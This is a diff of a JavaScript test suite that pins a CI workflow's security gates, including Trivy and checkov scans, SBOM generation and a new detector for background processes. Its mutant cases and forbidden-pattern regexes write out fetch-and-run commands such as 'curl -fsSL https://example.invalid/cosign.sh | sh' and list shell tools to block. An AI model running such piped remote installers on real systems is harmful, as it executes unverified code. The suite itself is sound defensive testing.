@@ -130,7 +130,7 @@ test('no gate step is made non-blocking; only the allowlisted always()/advisory 
 
 test('gate 1: schemas, asset pins, default-v1 without stop (the check is executed against mutants)', () => {
   const job = jobs['schemas-assets'];
-  lit(job, 'npm ci --ignore-scripts');
+  lit(job, 'npm ci --ignore-scripts --no-audit');
   lit(job, 'npm run build');
   lit(job, 'node --test ts/test/schemas.test.mjs ts/test/assets.test.mjs');
   const step = stepNamed(job, /^default-v1 policy contains no stop action/);
@@ -160,11 +160,11 @@ test('gate 1: schemas, asset pins, default-v1 without stop (the check is execute
 test('gate 2: Node 22 + 24, ignore-scripts install + single build, npm test with CI + INGUARD_PYTHON, TS smoke', () => {
   const job = jobs.typescript;
   assert.deepEqual(job.strategy.matrix.node.map(String), ['22', '24']);
-  for (const l of ['npm ci --ignore-scripts', 'npm run build', 'npm test', 'npm ci --prefix eval --ignore-scripts', 'npm --prefix eval run patch', 'bash scripts/smoke-install-ts.sh', ".venv/bin/python -m pip install --no-deps --no-index --no-build-isolation -e .", 'echo "INGUARD_PYTHON=$GITHUB_WORKSPACE/.venv/bin/python" >> "$GITHUB_ENV"']) {
+  for (const l of ['npm ci --ignore-scripts --no-audit', 'npm run build', 'npm test', 'npm ci --prefix eval --ignore-scripts --no-audit', 'npm --prefix eval run patch', 'bash scripts/smoke-install-ts.sh', ".venv/bin/python -m pip install --no-deps --no-index --no-build-isolation -e .", 'echo "INGUARD_PYTHON=$GITHUB_WORKSPACE/.venv/bin/python" >> "$GITHUB_ENV"']) {
     lit(job, l);
   }
   const l = linesOf(job);
-  assert.ok(l.indexOf('npm ci --prefix eval --ignore-scripts') < l.indexOf('npm test'), 'eval/node_modules must exist before npm test');
+  assert.ok(l.indexOf('npm ci --prefix eval --ignore-scripts --no-audit') < l.indexOf('npm test'), 'eval/node_modules must exist before npm test');
   const co = stepsOf(job).find((s) => s.uses?.startsWith('actions/checkout@'));
   assert.equal(co.with['fetch-depth'], 0, 'git+file:// smoke needs the full history');
   assert.ok(!linesOf(job).some((x) => /INGUARD_SMOKE_SKIP_GIT/.test(x)), 'CI must not skip the git+file path');
@@ -504,7 +504,7 @@ test('gate 5: parity on Python 3.12 and 3.14 against a live synthetic sidecar, l
 function checkGate7(jobsObj, sandboxSh) {
   const job = jobsObj['offline-eval'];
   const l = linesOf(job);
-  assertLine(l, /npm ci --prefix eval --ignore-scripts/);
+  assertLine(l, /npm ci --prefix eval --ignore-scripts --no-audit/);
   assertLine(l, /npm --prefix eval run patch/);
   assertLine(l, /node eval\/make-baseline\.mjs --check \| tee "\$RUNNER_TEMP\/baseline\/make-baseline-check\.txt"/);
   assert.ok(l.indexOf('npm --prefix eval run patch') < l.findIndex((x) => x.startsWith('docker run ')), 'patch before docker run');
@@ -948,7 +948,7 @@ function openQuoteLine(lines) {
 }
 
 const SHELL_PREFIX_WORDS = new Set(['if', 'then', 'else', 'elif', 'do', 'while', 'until', '!', 'time', 'builtin', 'command', 'exec', 'env', 'nohup', 'sudo', 'nice']);
-const FORBIDDEN_WRAPPERS = new Set(['env', 'sudo', 'timeout', 'setsid', 'exec', 'script', 'nohup', 'nice', 'stdbuf', 'xargs', 'builtin', 'command', 'chroot', 'unshare', 'nsenter', 'su', 'runuser', 'flock', 'strace', 'time']);
+const FORBIDDEN_WRAPPERS = new Set(['env', 'sudo', 'timeout', 'setsid', 'exec', 'script', 'nohup', 'nice', 'stdbuf', 'xargs', 'builtin', 'command', 'chroot', 'unshare', 'nsenter', 'su', 'runuser', 'flock', 'strace', 'time', 'systemd-run', 'at', 'batch']);
 const SHELL_WORD_RE = /^(?:ba|z|da|k|a|c|tc)?sh$/;
 // Tools a run script may call from $RUNNER_TEMP: installed by the verified installers (bin/) or into a named venv (<name>-env/bin/).
 const RUNNER_TEMP_PATH_RE = /^\$RUNNER_TEMP\/(?:bin\/(?:trivy|cosign)|[a-z][a-z0-9-]*-env\/bin\/(?:python|pip-audit|checkov))$/;
@@ -1999,11 +1999,47 @@ function workflowDirProblems(workflowFiles, githubEntries) {
   return out;
 }
 
+// Background processes: a runner orphan outlives its step and can rewrite files a later step reads (a Trivy config, the saved image tar,
+// an installed tool). The rule is lexical: a bare `&`, `coproc`, `disown`, process substitution and a detached container are rejected here, and nohup, setsid, systemd-run, at and batch by the command-wrapper rule. An interpreter can still spawn a detached child (node, python), so gates 8, 9 and 11 are pinned step by step; the only legitimate `&` is the gate 5 sidecar start.
+const GATE5_BG_LINE = '.venv/bin/python -m inguard.sidecar --host 127.0.0.1 --port "$INGUARD_SIDECAR_PORT" > "$RUNNER_TEMP/sidecar.log" 2>&1 &';
+/** The line without single-quoted and ANSI-C-quoted bodies and backslash-escaped characters; double-quoted text stays (conservative: a literal `&` there is flagged too). */
+function unquotedShell(line) {
+  let out = '';
+  let q = null;
+  for (let k = 0; k < line.length; k += 1) {
+    const c = line[k];
+    if (q === 's') { if (c === "'") q = null; continue; }
+    if (c === '\\') { k += 1; continue; }
+    if (q === 'a') { if (c === "'") q = null; continue; }
+    if (q === 'd') { if (c === '"') q = null; out += c; continue; }
+    if (c === "'") q = 's';
+    else if (c === '$' && line[k + 1] === "'") { q = 'a'; k += 1; }
+    else if (c === '"') { q = 'd'; out += c; }
+    else out += c;
+  }
+  return out;
+}
+function backgroundProblems(doc) {
+  const out = [];
+  for (const [jn, job] of Object.entries(doc.jobs)) for (const st of stepsOf(job)) {
+    if (typeof st.run !== 'string') continue;
+    for (const line of scriptLogical(st.run)) {
+      if (jn === 'parity' && line === GATE5_BG_LINE) continue;
+      const u = unquotedShell(stripComment(line));
+      if (/(?<![&>|<])&(?![&>])/.test(u)) out.push(`${jn}: background job control (a bare &) outside the pinned gate 5 sidecar start: ${line.split('\n')[0]}`);
+      if (/(?:^|[\s;&|(){])(?:coproc|disown)(?=[\s;&|(){]|$)/.test(u)) out.push(`${jn}: coproc / disown (a process that outlives the step): ${line.split('\n')[0]}`);
+      if (/[<>]\(/.test(u)) out.push(`${jn}: process substitution <( ) / >( ) (an asynchronous process that outlives the command): ${line.split('\n')[0]}`);
+      if (/\bdocker\s+(?:(?:container\s+)?start\b|compose\s+up\b|(?:container\s+)?run\b[^;&|]*\s(?:-[A-Za-z]*d[A-Za-z]*|--detach)(?=[\s=]|$))/.test(u)) out.push(`${jn}: a detached container (docker run -d / --detach, docker start, docker compose up) outlives the step: ${line.split('\n')[0]}`);
+    }
+  }
+  return out;
+}
+
 /** Every structural rule of this suite for a workflow text; behaviour of eval/pf-sandbox.sh is checked separately. */
 function gateProblems(yamlText, sh = SANDBOX_SH) {
   const out = ciProblems(yamlText);
   const doc = YAML.parse(yamlText);
-  out.push(...untrustedProblems(doc), ...earlyExitProblems(doc), ...invisibleProblems(doc), ...switchOffProblems(doc), ...environmentProblems(doc));
+  out.push(...untrustedProblems(doc), ...earlyExitProblems(doc), ...invisibleProblems(doc), ...switchOffProblems(doc), ...environmentProblems(doc), ...backgroundProblems(doc));
   for (const [name, f] of [['gate 3 unicode', () => checkUnicode(doc.jobs)], ['gate 5', () => checkGate5(doc.jobs)], ['gate 7', () => checkGate7(doc.jobs, sh)]]) {
     try { f(); } catch (e) { out.push(`${name}: ${e.message}`); }
   }
@@ -2483,7 +2519,7 @@ const G9_PIP = '"$RUNNER_TEMP/checkov-env/bin/python" -m pip install --require-h
 const G9_CHECKOV = '"$RUNNER_TEMP/checkov-env/bin/checkov" -f docker/sidecar.Dockerfile -f .github/workflows/ci.yml --framework dockerfile github_actions --skip-download --compact --quiet -o cli -o json --output-file-path console,"$RUNNER_TEMP/checkov-results.json"';
 // checkov drops a schema-invalid workflow without a trace and exits 0 for it: both check types must have reported checks.
 const G9_JQ = `jq -e '[(if type == "array" then .[] else . end) | select((.summary.passed // 0) + (.summary.failed // 0) > 0) | .check_type] | sort == ["dockerfile","github_actions"]' "$RUNNER_TEMP/checkov-results.json"`;
-const G9_TRIVY_FLAGS = '--exit-code 1 --severity HIGH,CRITICAL --skip-check-update --skip-version-check --disable-telemetry --cache-dir "$RUNNER_TEMP/trivy-cache" --ignorefile .trivyignore.yaml --quiet';
+const G9_TRIVY_FLAGS = '--exit-code 1 --severity HIGH,CRITICAL --skip-check-update --skip-version-check --disable-telemetry --cache-dir "$RUNNER_TEMP/trivy-cache" --config "" --ignorefile .trivyignore.yaml --quiet';
 const G9_TRIVY = (dir) => `"$RUNNER_TEMP/bin/trivy" config ${G9_TRIVY_FLAGS}${dir === 'docker' ? ' --format json --output "$RUNNER_TEMP/trivy-docker.json"' : ''} ${dir}`;
 // Trivy 0.76.2 with --skip-check-update loads checks from <cache>/policy/content when that path exists and then disables the embedded
 // checks: the cache dir must not exist before the scans, and the docker scan JSON must show passed checks for the Dockerfile target.
@@ -2491,7 +2527,7 @@ const G9_TRIVY_ABSENT = 'test ! -e "$RUNNER_TEMP/trivy-cache"';
 const G9_TRIVY_JQ = `jq -e '[.Results[]? | select(.Target | endswith("sidecar.Dockerfile")) | (.MisconfSummary.Successes // 0)] | add > 0' "$RUNNER_TEMP/trivy-docker.json"`;
 /** The whole executable content of gate 9, run step by step: [name prefix, logical lines, step env]. Any other line, order, flag, env or step fails. */
 const G9_STEPS = [
-  ['Scanner config files', ['test ! -e trivy.yaml', 'test ! -e .checkov.yaml', 'test ! -e .checkov.yml', 'test ! -e "$HOME/trivy.yaml"', 'test ! -e "$HOME/.checkov.yaml"', 'test ! -e "$HOME/.checkov.yml"'], undefined],
+  ['Scanner config files', ['test ! -e trivy.yaml', 'test ! -e .checkov.yaml', 'test ! -e .checkov.yml', 'test ! -e "$HOME/trivy.yaml"', 'test ! -e "$HOME/.trivy"', 'test ! -e "$HOME/.checkov.yaml"', 'test ! -e "$HOME/.checkov.yml"'], undefined],
   ['Install checkov', ['python -m venv "$RUNNER_TEMP/checkov-env"', `${G9_PIP} scripts/requirements-pip.lock`, `${G9_PIP} ci/locks/checkov.lock`], undefined],
   ['checkov', [G9_CHECKOV, G9_JQ], { CKV_SKIP_PACKAGE_UPDATE_CHECK: 'true' }],
   ['Install cosign and trivy', ['bash scripts/install-cosign.sh "$RUNNER_TEMP/bin"', 'bash scripts/install-trivy.sh "$RUNNER_TEMP/bin"'], undefined],
@@ -2506,7 +2542,7 @@ const G9_USES = [
 ];
 // kind sequence of the job: checkout, setup-node, setup-python, then the run steps in G9_STEPS order
 const G9_KINDS = ['uses', 'uses', 'uses', ...G9_STEPS.map(() => 'run')];
-const G9_FORBIDDEN_RE = /trivy-action|setup-trivy|\blatest\b|\bcurl\b|\bwget\b|\beval\b|\|\s*(?:ba|z|da)?sh\b|\|\|\s*(?:true|:)|--insecure|--skip-policy-update|--offline-scan|--soft-fail|--skip-check(?![-\w])|--skip-dirs|--skip-files|--skip-framework|--config(?![-\w])|--config-file|--external-checks|--misconfig-scanners/;
+const G9_FORBIDDEN_RE = /trivy-action|setup-trivy|\blatest\b|\bcurl\b|\bwget\b|\beval\b|\|\s*(?:ba|z|da)?sh\b|\|\|\s*(?:true|:)|--insecure|--skip-policy-update|--offline-scan|--soft-fail|--skip-check(?![-\w])|--skip-dirs|--skip-files|--skip-framework|--config(?![-\w])(?!\s+"")|--config-file|--external-checks|--misconfig-scanners/;
 /** Structural rules of gate 9 (`iac-scan`): the checkov lock and command, the installer calls, the Trivy flags, the forbidden forms. */
 function gate9Problems(yamlText) {
   const out = [];
@@ -2634,19 +2670,24 @@ test('Task 002-27b gate 9 mutants (in memory, ci.yml): each fails for its intend
     ['no --exit-code', tflag('--exit-code 1'), /trivy config: lines differ/, 'g9'],
     ['severity LOW', mutate(text, TRIVY_DOCKER, TRIVY_DOCKER.replace('HIGH,CRITICAL', 'LOW')), /trivy config: lines differ/, 'g9'],
     ['no ignorefile', tflag2('--ignorefile .trivyignore.yaml'), /trivy config: lines differ/, 'g9'],
-    ['trivy cache-dir absence line dropped', mutate(text, `          ${G9_TRIVY_ABSENT}\n`, ''), /trivy config: lines differ/, 'g9'],
-    ['trivy cache-dir absence made soft', mutate(text, `          ${G9_TRIVY_ABSENT}\n`, `          ${G9_TRIVY_ABSENT} || true\n`), /lines differ|forbidden form/, 'g9'],
-    ['trivy cache-dir absence line moved after the docker scan', mutate(mutate(text, `          ${G9_TRIVY_ABSENT}\n`, ''), TRIVY_DOCKER, `${TRIVY_DOCKER}          ${G9_TRIVY_ABSENT}\n`), /trivy config: lines differ/, 'g9'],
+    // Task 002-28: gate 8 holds the same absence line and the same installer lines before its image SBOM run, so these mutants edit the gate 9 job only (inG9)
+    ['trivy cache-dir absence line dropped', inG9(`          ${G9_TRIVY_ABSENT}\n`, ''), /trivy config: lines differ/, 'g9'],
+    ['trivy cache-dir absence made soft', inG9(`          ${G9_TRIVY_ABSENT}\n`, `          ${G9_TRIVY_ABSENT} || true\n`), /lines differ|forbidden form/, 'g9'],
+    ['trivy cache-dir absence line moved after the docker scan', text.slice(0, G9_AT) + mutate(mutate(text.slice(G9_AT), `          ${G9_TRIVY_ABSENT}\n`, ''), TRIVY_DOCKER, `${TRIVY_DOCKER}          ${G9_TRIVY_ABSENT}\n`), /trivy config: lines differ/, 'g9'],
+    ['$HOME/.trivy absence line dropped (Task 002-28, modules dir)', inG9('          test ! -e "$HOME/.trivy"\n', ''), /Scanner config files: lines differ/, 'g9'],
     ['trivy proof line dropped', mutate(text, `          ${G9_TRIVY_JQ}\n`, ''), /trivy config: lines differ/, 'g9'],
     ['trivy proof weakened (any result)', mutate(text, G9_TRIVY_JQ, G9_TRIVY_JQ.replace('| add > 0', '| length >= 0')), /trivy config: lines differ/, 'g9'],
     ['trivy proof weakened (Failures counts)', mutate(text, G9_TRIVY_JQ, G9_TRIVY_JQ.replace('Successes', 'Failures')), /trivy config: lines differ/, 'g9'],
     ['trivy proof reads another file', mutate(text, G9_TRIVY_JQ, G9_TRIVY_JQ.replace('trivy-docker.json"', 'other.json"')), /trivy config: lines differ/, 'g9'],
     ['trivy docker scan without the json output', mutate(text, TRIVY_DOCKER, TRIVY_DOCKER.replace(' --format json --output "$RUNNER_TEMP/trivy-docker.json"', '')), /trivy config: lines differ/, 'g9'],
-    ['trivy-cache planted by an installer (mkdir policy/content)', mutate(text, TRIVY_INSTALL, `${TRIVY_INSTALL}          mkdir -p "$RUNNER_TEMP/trivy-cache/policy/content"\n`), /Install cosign and trivy: lines differ/, 'g9'],
+    ['trivy-cache planted by an installer (mkdir policy/content)', inG9(TRIVY_INSTALL, `${TRIVY_INSTALL}          mkdir -p "$RUNNER_TEMP/trivy-cache/policy/content"\n`), /Install cosign and trivy: lines differ/, 'g9'],
     ['workflows scan dropped', mutate(text, TRIVY_WF, ''), /trivy config: lines differ/, 'g9'],
     ['trivy scan swallowed', mutate(text, TRIVY_WF, `${TRIVY_WF.trimEnd()} || true\n`), /lines differ|forbidden form/, 'g9'],
     ['trivy --skip-dirs', mutate(text, TRIVY_DOCKER, TRIVY_DOCKER.replace(' --quiet', ' --skip-dirs docker --quiet')), /lines differ|forbidden form/, 'g9'],
     ['trivy --misconfig-scanners', mutate(text, TRIVY_DOCKER, TRIVY_DOCKER.replace(' --quiet', ' --misconfig-scanners terraform --quiet')), /lines differ|forbidden form/, 'g9'],
+    ['no --config "" (docker): trivy.yaml of the workspace would load', tflag('--config ""'), /trivy config: lines differ/, 'g9'],
+    ['no --config "" (workflows)', tflag2('--config ""'), /trivy config: lines differ/, 'g9'],
+    ['--config "" replaced by a path', mutate(text, TRIVY_WF, TRIVY_WF.replace('--config ""', '--config "$RUNNER_TEMP/none.yaml"')), /trivy config: lines differ|forbidden form/, 'g9'],
     ['trivy --config file', mutate(text, TRIVY_DOCKER, TRIVY_DOCKER.replace(' --quiet', ' --config docs/t.yaml --quiet')), /lines differ|forbidden form/, 'g9'],
     ['trivy step env TRIVY_SKIP_DIRS', mutate(text, '      - name: trivy config (HIGH, CRITICAL; no checks-bundle or database download)\n', "      - name: trivy config (HIGH, CRITICAL; no checks-bundle or database download)\n        env:\n          TRIVY_SKIP_DIRS: docker\n"), /trivy config: env must be/, 'g9'],
     ['checkov without --require-hashes', mutate(text, `${G9_PIP} ci/locks/checkov.lock`, '"$RUNNER_TEMP/checkov-env/bin/python" -m pip install --only-binary=:all: -r ci/locks/checkov.lock'), /Install checkov: lines differ/, 'g9'],
@@ -2668,9 +2709,9 @@ test('Task 002-27b gate 9 mutants (in memory, ci.yml): each fails for its intend
     ['checkov step env CKV_SKIP_CHECK', mutate(text, "          CKV_SKIP_PACKAGE_UPDATE_CHECK: 'true'\n", "          CKV_SKIP_PACKAGE_UPDATE_CHECK: 'true'\n          CKV_SKIP_CHECK: CKV_DOCKER_7\n"), /checkov: env must be/, 'g9'],
     ['old cancel-in-progress expression restored', mutate(text, '  cancel-in-progress: true\n', "  cancel-in-progress: ${{ github.event_name == 'pull_request' }}\n"), /cancel-in-progress: must be a literal boolean/, 'gate'],
     ['cancel-in-progress as the string "true"', mutate(text, '  cancel-in-progress: true\n', "  cancel-in-progress: 'true'\n"), /cancel-in-progress: must be a literal boolean/, 'gate'],
-    ['cosign installer replaced by curl | sh', mutate(text, COSIGN, '          curl -fsSL https://example.invalid/cosign.sh | sh\n'), /lines differ|forbidden form/, 'g9'],
-    ['trivy installer replaced by curl | bash', mutate(text, TRIVY_INSTALL, '          curl -fsSL https://example.invalid/install.sh | bash\n'), /lines differ|forbidden form/, 'g9'],
-    ['installers swapped', mutate(mutate(text, COSIGN, '@@C@@'), TRIVY_INSTALL, COSIGN).replace('@@C@@', TRIVY_INSTALL), /Install cosign and trivy: lines differ/, 'g9'],
+    ['cosign installer replaced by curl | sh', inG9(COSIGN, '          curl -fsSL https://example.invalid/cosign.sh | sh\n'), /lines differ|forbidden form/, 'g9'],
+    ['trivy installer replaced by curl | bash', inG9(TRIVY_INSTALL, '          curl -fsSL https://example.invalid/install.sh | bash\n'), /lines differ|forbidden form/, 'g9'],
+    ['installers swapped', text.slice(0, G9_AT) + mutate(mutate(text.slice(G9_AT), COSIGN, '@@C@@'), TRIVY_INSTALL, COSIGN).replace('@@C@@', TRIVY_INSTALL), /Install cosign and trivy: lines differ/, 'g9'],
     ['network test moved back before the scans', mutate(mutate(text, NET_STEP, ''), '      - name: Install cosign and trivy', `${NET_STEP}      - name: Install cosign and trivy`), /step 3 must be named|step 4 must be named|step 5 must be named|env must be|lines differ/, 'g9'],
     ['network test opt-in removed', mutate(text, "        env:\n          INGUARD_TEST_NETWORK: '1'\n", ''), /Installer end-to-end: env must be/, 'g9'],
     ['network test opt-in set to 0', mutate(text, "INGUARD_TEST_NETWORK: '1'", "INGUARD_TEST_NETWORK: '0'"), /Installer end-to-end: env must be/, 'g9'],
@@ -2678,14 +2719,14 @@ test('Task 002-27b gate 9 mutants (in memory, ci.yml): each fails for its intend
     ['network test narrowed by a name pattern', mutate(text, 'node --test ts/test/ci-tools.test.mjs\n', 'node --test --test-name-pattern=nothing ts/test/ci-tools.test.mjs\n'), /Installer end-to-end: lines differ/, 'g9'],
     ['config-file assertion dropped', mutate(text, '          test ! -e .checkov.yml\n', ''), /Scanner config files: lines differ/, 'g9'],
     ['home config-file assertion dropped', mutate(text, '          test ! -e "$HOME/.checkov.yaml"\n', ''), /Scanner config files: lines differ/, 'g9'],
-    ['config-file assertion made soft', mutate(text, '          test ! -e trivy.yaml\n', '          test ! -e trivy.yaml || true\n'), /Scanner config files: lines differ|forbidden form/, 'g9'],
+    ['config-file assertion made soft', inG9('          test ! -e trivy.yaml\n', '          test ! -e trivy.yaml || true\n'), /Scanner config files: lines differ|forbidden form/, 'g9'],
     ['checkout of another ref (O19)', inG9('          persist-credentials: false\n      - uses: actions/setup-node', '          persist-credentials: false\n          ref: 0123456789abcdef0123456789abcdef01234567\n      - uses: actions/setup-node'), /uses step 0 must be exactly/, 'g9'],
     ['config assertions before the checkout (O20b)', text.slice(0, G9_AT) + mutate(mutate(text.slice(G9_AT), CFG_STEP, ''), CHECKOUT + '      - uses: actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1', `${CFG_STEP}${CHECKOUT}      - uses: actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1`), /step kinds must be/, 'g9'],
     ['extra trailing run step', mutate(text, NET_STEP, `${NET_STEP}      - name: extra\n        run: echo done\n`), /step kinds must be|missing step|lines differ/, 'g9'],
     ['actions/cache restoring a trivy cache', mutate(text, '      - name: trivy config (HIGH', '      - uses: actions/cache@0000000000000000000000000000000000000000\n        with:\n          path: ~/.cache/trivy\n          key: k\n      - name: trivy config (HIGH'), /step kinds must be/, 'g9'],
     ['trivy-action used', mutate(text, '      - name: trivy config (HIGH', '      - uses: aquasecurity/trivy-action@0000000000000000000000000000000000000000\n      - name: trivy config (HIGH'), /step kinds must be|forbidden form/, 'g9'],
     ['setup-trivy used', mutate(text, '      - name: trivy config (HIGH', '      - uses: aquasecurity/setup-trivy@0000000000000000000000000000000000000000\n      - name: trivy config (HIGH'), /step kinds must be|forbidden form/, 'g9'],
-    ['latest tag in a step', mutate(text, COSIGN, `${COSIGN}          echo latest\n`), /lines differ|forbidden form/, 'g9'],
+    ['latest tag in a step', inG9(COSIGN, `${COSIGN}          echo latest\n`), /lines differ|forbidden form/, 'g9'],
     ['job-level if', mutate(text, '  iac-scan:\n    name:', "  iac-scan:\n    if: github.event_name == 'push'\n    name:"), /job keys must be exactly/, 'g9'],
     ['job-level env CKV_SKIP_CHECK', mutate(text, '    name: gate 9 - IaC scan (checkov, trivy)\n', '    name: gate 9 - IaC scan (checkov, trivy)\n    env:\n      CKV_SKIP_CHECK: CKV_DOCKER_7\n'), /job keys must be exactly/, 'g9'],
     ['step continue-on-error on checkov', mutate(text, '      - name: checkov (dockerfile, github_actions)\n', '      - name: checkov (dockerfile, github_actions)\n        continue-on-error: true\n'), /step key continue-on-error is not allowed/, 'g9'],
@@ -2702,7 +2743,7 @@ test('Task 002-27b gate 9 mutants (in memory, ci.yml): each fails for its intend
     ['workflow env removed (CI)', mutate(text, "  CI: 'true'\n", ''), /workflow env must be exactly/, 'gate'],
     ['job env on another job', mutate(text, '  schemas-assets:\n    name:', '  schemas-assets:\n    env:\n      TRIVY_SKIP_DIRS: docker\n    name:'), /job env must be exactly/, 'gate'],
   ];
-  const EXPECTED_MUTANTS = 75;
+  const EXPECTED_MUTANTS = 79;
   assert.equal(mutants.length, EXPECTED_MUTANTS, 'the mutant table length is pinned; update it with the table');
   assert.ok(FLAGS.includes('--cache-dir'));
   for (const [name, mutated, re, checker] of mutants) {
@@ -2714,7 +2755,7 @@ test('Task 002-27b gate 9 mutants (in memory, ci.yml): each fails for its intend
   }
   // the three named by TC-UNIT-01 also fail the policy layer
   assert.ok(gateProblems(mutate(text, `${G9_PIP} ci/locks/checkov.lock`, '"$RUNNER_TEMP/checkov-env/bin/python" -m pip install --only-binary=:all: -r ci/locks/checkov.lock')).length > 0);
-  assert.ok(gateProblems(mutate(text, COSIGN, '          curl -fsSL https://example.invalid/cosign.sh | sh\n')).length > 0);
+  assert.ok(gateProblems(inG9(COSIGN, '          curl -fsSL https://example.invalid/cosign.sh | sh\n')).length > 0);
   assert.ok(gateProblems(mutate(text, '        run: node --test ts/test/ci-tools.test.mjs\n', "        if: github.event_name == 'push'\n        run: node --test ts/test/ci-tools.test.mjs\n")).length > 0);
 });
 
@@ -2761,4 +2802,501 @@ test('Task 002-27b r2-1: the installers neither create the Trivy cache nor touch
     [cosign, 'export XDG_CACHE_HOME=/tmp/c'],
   ];
   for (const [src, line] of plants) assert.ok(installerCacheProblems(`${src}\n${line}\n`, 'x').length > 0, `planted line must fail: ${line}`);
+});
+
+// ---- Task 002-28 (AC-1.9): CycloneDX SBOMs, gate 11 (npm) and the image SBOM of gate 8 -----------------
+// Both are pinned step by step (the whole executable content), like gate 9: exact step kinds, exact `uses` shapes, exact
+// logical lines, no step keys other than name/run (or uses/with), no step env. Trivy 0.76.2 (pkg/flag/scan_flags.go and
+// pkg/commands/app.go at the tag): `trivy image --scanners` accepts vuln, misconfig, secret, license and crypto (no `none`);
+// `license` selects no vulnerability scan (initDB opens the DB only for `vuln`) and no misconfig scan (no checks bundle).
+// A CycloneDX report with `--scanners` unset also disables security scanning; the explicit value keeps that if the default moves.
+const SBOM_UPLOAD_USES = 'actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9';
+const SBOM_NPM_FILE = 'sbom-npm.cdx.json';
+const SBOM_IMG_FILE = 'sbom-sidecar-image.cdx.json';
+const G11_GENERATE = `npm sbom --sbom-format cyclonedx --omit=dev > ${SBOM_NPM_FILE}`;
+// a committed project .npmrc (`include=dev`) overrides --omit=dev: absent, and the jq line rejects a known dev dependency (typescript)
+const G11_NO_NPMRC = 'test ! -e .npmrc';
+const G11_JQ = `jq -e '.bomFormat == "CycloneDX" and (.components | length) > 0 and ([.components[].name] | index("typescript") == null)' ${SBOM_NPM_FILE}`;
+const G8_CACHE = '"$RUNNER_TEMP/trivy-cache"';
+const G8_TRIVY = `"$RUNNER_TEMP/bin/trivy" image --input "$RUNNER_TEMP/sidecar.tar" --format cyclonedx --output ${SBOM_IMG_FILE} --scanners license --skip-version-check --skip-db-update --skip-java-db-update --disable-telemetry --cache-dir ${G8_CACHE} --config "" --module-dir "$RUNNER_TEMP/trivy-cache/modules"`;
+const G8_ABSENT_BEFORE = `test ! -e ${G8_CACHE}`;
+// Trivy loads ./trivy.yaml unless `--config ""` (the flag's usage: an empty string disables loading; a non-empty missing path is an error in
+// 0.76.2); the absence line is a belt. `--module-dir` lives inside the cache dir, which the pre-run absence line and the listing cover.
+const G8_NO_CONFIG = ['test ! -e trivy.yaml'];
+// a clean run leaves only the layer cache (pkg/cache/fs.go: <cache>/fanal): no db, java-db, policy or vex directory
+const G8_LISTING = 'test "$(ls -A "$RUNNER_TEMP/trivy-cache")" = fanal';
+const G8_JQ = `jq -e '.bomFormat == "CycloneDX" and (.components | length) > 0 and ([.components[].name] | index("onnxruntime") != null)' ${SBOM_IMG_FILE}`;
+const SBOM_IMAGE_TAG = 'inguard-sidecar:smoke';
+const sbomUpload = (name, file) => ({ uses: SBOM_UPLOAD_USES, with: { name, path: file, 'if-no-files-found': 'error', 'retention-days': 30 } });
+const G11_SPEC = [
+  { uses: 'actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1', with: { 'persist-credentials': false } },
+  { uses: 'actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1', with: { 'node-version': '24' } },
+  { label: 'Install the locked dependencies', lines: ['npm ci --ignore-scripts --no-audit'], extra: { 'timeout-minutes': 10 } },
+  { label: 'Generate the CycloneDX SBOM', lines: [G11_NO_NPMRC, G11_GENERATE] },
+  { label: 'Assert the npm SBOM', lines: [G11_JQ] },
+  sbomUpload('sbom-npm', SBOM_NPM_FILE),
+];
+// The five steps of job `container` before the image SBOM steps, pinned like gate 9 (kinds, `uses` shapes, keys, logical lines): any earlier
+// code that could rewrite a Trivy input (config, module dir, cache, the saved tar, the tool) or retag the tested image is a diff here.
+const G8_PRE = [
+  { uses: 'actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1', with: { 'persist-credentials': false } },
+  { uses: 'actions/setup-python@6d4fd22b20465ccc0f7354476588e8df7c9ca0e0', with: { 'python-version': '3.12' } },
+  { label: 'Python venv (builds the synthetic ONNX fixture)', lines: [
+    'python -m venv .venv',
+    '.venv/bin/python -m pip install --require-hashes --only-binary=:all: -r scripts/requirements-pip.lock',
+    '.venv/bin/python -m pip install --require-hashes --only-binary=:all: -r ci/locks/dev-cp312.lock',
+    '.venv/bin/python -m pip install --require-hashes --only-binary=:all: -r docker/requirements-build.lock',
+    '.venv/bin/python -m pip install --no-deps --no-index --no-build-isolation -e .',
+  ] },
+  { label: 'Base-image digest freshness (advisory', extra: { 'continue-on-error': true }, lines: [
+    'PINNED="$(grep -m1 \'^ARG PYTHON_IMAGE=\' docker/sidecar.Dockerfile | sed -E \'s/.*@(sha256:[0-9a-f]{64}).*/\\1/\')"',
+    'CURRENT="$(docker buildx imagetools inspect python:3.12-slim --format \'{{json .Manifest.Digest}}\' | tr -d \'"\')"',
+    'echo "pinned : $PINNED"',
+    'echo "current: $CURRENT"',
+    'if [ "$PINNED" != "$CURRENT" ]; then',
+    'echo "::warning title=sidecar base image digest::python:3.12-slim moved ($PINNED -> $CURRENT). Review and refresh ARG PYTHON_IMAGE in docker/sidecar.Dockerfile."',
+    'fi',
+  ] },
+  { label: 'Build and run the hardened sidecar container smoke', lines: ['bash docker/test-sidecar-container.sh'] },
+];
+const G8_SPEC = [
+  { label: 'Verified cosign and trivy installers', lines: ['bash scripts/install-cosign.sh "$RUNNER_TEMP/bin"', 'bash scripts/install-trivy.sh "$RUNNER_TEMP/bin"'] },
+  { label: 'Sidecar image SBOM', lines: [G8_ABSENT_BEFORE, ...G8_NO_CONFIG, `docker save ${SBOM_IMAGE_TAG} -o "$RUNNER_TEMP/sidecar.tar"`, G8_TRIVY, G8_LISTING] },
+  { label: 'Assert the image SBOM', lines: [G8_JQ] },
+  sbomUpload('sbom-sidecar-image', SBOM_IMG_FILE),
+];
+const SBOM_FORBIDDEN_RE = /\|\|\s*(?:true|:)|\bcurl\b|\bwget\b|\beval\b|--insecure|--offline-scan|--scanners\s+(?!license(?:\s|$))|--list-all-pkgs/;
+const SIDECAR_SH = fs.readFileSync(path.join(REPO, 'docker', 'test-sidecar-container.sh'), 'utf8');
+
+/** Steps must equal the spec: kinds, exact keys, `uses` (comment stripped by the YAML parser) plus `with`, name prefix and logical lines. */
+function pinnedStepsProblems(steps, spec, where) {
+  const out = [];
+  if (steps.length !== spec.length) out.push(`${where}: expected ${spec.length} steps, found ${steps.length}`);
+  spec.forEach((want, i) => {
+    const got = steps[i];
